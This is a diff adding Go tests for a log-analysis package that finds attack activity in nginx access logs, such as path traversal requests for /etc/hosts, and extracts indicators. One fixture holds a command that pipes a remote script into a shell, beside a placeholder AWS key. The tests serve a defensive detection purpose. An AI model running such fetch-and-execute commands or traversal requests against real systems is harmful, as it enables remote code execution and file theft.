@@ -1,6 +1,7 @@
 package trace
 
 import (
+	"fmt"
 	"maps"
 	"slices"
 	"strings"
@@ -268,6 +269,120 @@ func TestBuildReadsACommandInARequest(t *testing.T) {
 			if h.Name == tt.activity && h.Evidence[0].Text != tt.text {
 				t.Errorf("%s quotes %q, want %q", tt.activity, h.Evidence[0].Text, tt.text)
 			}
+		}
+	}
+}
+
+// A target that ends in a backslash or a backtick does not join its request
+// to the next: what the next request shows stands on its own line, with its
+// own client, and the request before it shows nothing.
+func TestBuildKeepsARequestOnItsLine(t *testing.T) {
+	const visits = `198.51.100.1 - - [08/Sep/2026:04:00:01 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.2 - - [08/Sep/2026:04:00:02 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.3 - - [08/Sep/2026:04:00:03 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.4 - - [08/Sep/2026:04:00:04 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.5 - - [08/Sep/2026:04:00:05 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+`
+	const traversal = `203.0.113.66 - - [08/Sep/2026:04:01:01 +0000] "GET /download?f=..%2F..%2Fetc%2Fhosts HTTP/1.1" 200 120 "-" "Example Client/1.0"` + "\n"
+	for _, end := range []string{"%5C", "%60", `\\`, "?a=%5C", "?a=`"} {
+		t.Run(end, func(t *testing.T) {
+			text := visits + `198.51.100.9 - - [08/Sep/2026:04:01:00 +0000] "GET /a` + end + ` HTTP/1.1" 200 10 "-" "Example Browser/2.0"` + "\n" + traversal
+			files := []evidence.File{{Path: "var/log/nginx/access.log", Role: evidence.Output}}
+			s := buildLogs(t, files, map[string]string{files[0].Path: text})[files[0].Path]
+			if len(s.Activities) != 1 || s.Activities[0].Name != "PathTraversalRequest" || s.Activities[0].Lines != 1 {
+				t.Fatalf("activities %+v, want PathTraversalRequest on one line", s.Activities)
+			}
+			e := s.Activities[0].Evidence[0]
+			if e.Line != 7 || e.Last != 0 || !slices.Equal(e.By, []activity.Subject{{Label: "asked by", Value: "203.0.113.66"}}) {
+				t.Errorf("evidence %+v, want line 7 alone, asked by 203.0.113.66", e)
+			}
+			for _, m := range s.Matches {
+				if m.Value == "198.51.100.9" {
+					t.Errorf("the visitor is an indicator: %+v", m)
+				}
+			}
+		})
+	}
+}
+
+// A text is a log only when all of it is: an output that opens with the lines
+// of a log shows what it shows without them, a log cut short is still a log,
+// and one with a line of prose amid its requests is read as text.
+func TestBuildReadsALogOnlyWhenAllOfItIs(t *testing.T) {
+	const visits = `198.51.100.1 - - [08/Sep/2026:04:00:01 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.2 - - [08/Sep/2026:04:00:02 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.3 - - [08/Sep/2026:04:00:03 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.4 - - [08/Sep/2026:04:00:04 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+198.51.100.5 - - [08/Sep/2026:04:00:05 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"
+`
+	const rest = "aws_access_key_id = AKIAIOSFODNN7EXAMPLE\ncurl -s http://203.0.113.77/x.sh | sh\n"
+	files := []evidence.File{
+		{Path: "tmp/out.txt", Role: evidence.Output},
+		{Path: "tmp/rest.txt", Role: evidence.Output},
+		{Path: "var/log/nginx/access.log", Role: evidence.Output},
+		{Path: "var/log/nginx/access.log.1", Role: evidence.Output},
+	}
+	texts := map[string]string{
+		files[0].Path: visits + rest,
+		files[1].Path: rest,
+		files[2].Path: visits + visits[:60],
+		files[3].Path: visits + "the log was rotated here\n" + visits,
+	}
+	steps := buildLogs(t, files, texts)
+	for _, tt := range []struct {
+		path, log string
+	}{
+		{files[0].Path, ""}, {files[1].Path, ""}, {files[2].Path, "combined"}, {files[3].Path, ""},
+	} {
+		if s := steps[tt.path]; s.Log != tt.log {
+			t.Errorf("%s: Log = %q, want %q", tt.path, s.Log, tt.log)
+		}
+	}
+	got, want := steps[files[0].Path].Activities, steps[files[1].Path].Activities
+	if len(got) == 0 || !slices.Equal(activityNames(steps[files[0].Path]), activityNames(steps[files[1].Path])) {
+		t.Fatalf("activities %q, want %q", activityNames(steps[files[0].Path]), activityNames(steps[files[1].Path]))
+	}
+	for i := range got {
+		if got[i].Evidence[0].Line != want[i].Evidence[0].Line+5 || got[i].Evidence[0].Text != want[i].Evidence[0].Text {
+			t.Errorf("%s: %+v, want %+v five lines on", got[i].Name, got[i].Evidence[0], want[i].Evidence[0])
+		}
+	}
+	values := func(s Step) map[string]bool {
+		held := map[string]bool{}
+		for _, m := range s.Matches {
+			held[m.Value] = true
+		}
+		return held
+	}
+	for value := range values(steps[files[1].Path]) {
+		if !values(steps[files[0].Path])[value] {
+			t.Errorf("%s is an indicator of the text alone, not of the text after the lines of a log", value)
+		}
+	}
+}
+
+// A user agent is kept as an indicator cut to the 200 bytes a line of
+// evidence keeps, so a client that sends long ones adds no more than that.
+func TestBuildCutsAUserAgent(t *testing.T) {
+	var b strings.Builder
+	b.WriteString(`203.0.113.9 - - [08/Sep/2026:04:00:01 +0000] "GET /x?f=../../etc/hosts HTTP/1.1" 200 1 "-" "A"` + "\n")
+	for i := range 3 {
+		fmt.Fprintf(&b, `203.0.113.9 - - [08/Sep/2026:04:00:02 +0000] "GET /p HTTP/1.1" 200 1 "-" "%05d%s"`+"\n", i, strings.Repeat("Z", 5000))
+	}
+	files := []evidence.File{{Path: "var/log/nginx/access.log", Role: evidence.Output}}
+	s := buildLogs(t, files, map[string]string{files[0].Path: b.String()})[files[0].Path]
+	var agents []string
+	for _, m := range s.Matches {
+		if m.Type == UserAgent {
+			agents = append(agents, m.Value)
+		}
+	}
+	if len(agents) != 4 {
+		t.Fatalf("user agents %d, want 4", len(agents))
+	}
+	for i, a := range agents[1:] {
+		if want := fmt.Sprintf("%05d", i) + strings.Repeat("Z", maxLine-8) + "..."; a != want {
+			t.Errorf("user agent %d is %d bytes, want %d ending in ...", i, len(a), len(want))
 		}
 	}
 }
